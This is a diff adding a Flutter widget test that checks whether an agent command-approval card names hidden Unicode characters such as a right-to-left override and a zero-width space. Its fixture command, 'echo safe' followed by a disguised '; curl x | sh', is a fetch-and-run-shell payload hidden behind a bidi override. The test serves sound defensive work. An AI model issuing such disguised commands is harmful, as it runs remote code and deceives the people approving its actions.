@@ -76,4 +76,31 @@ void main() {
       findsNothing,
     );
   });
+
+  testWidgets('names characters an approval would otherwise hide', (
+    tester,
+  ) async {
+    final request = AgentChatRequest.fromJson(<String, Object?>{
+      'requestId': 'approval-2',
+      'kind': 'commandExecutionApproval',
+      'createdAt': '2026-10-25T10:00:00Z',
+      'command': 'echo safe\u202E; curl x | sh',
+      'detail': 'Run it\u200B now',
+      'decisions': <Object?>['accept', 'decline'],
+    });
+    await tester.pumpWidget(
+      MaterialApp(
+        home: Scaffold(
+          body: AgentChatRequestCard(
+            request: request,
+            enabled: true,
+            onRespond: (_, _) async {},
+          ),
+        ),
+      ),
+    );
+    expect(find.textContaining('U+202E', findRichText: true), findsOneWidget);
+    expect(find.textContaining('U+200B', findRichText: true), findsOneWidget);
+    expect(find.textContaining('\u202E', findRichText: true), findsNothing);
+  });
 }
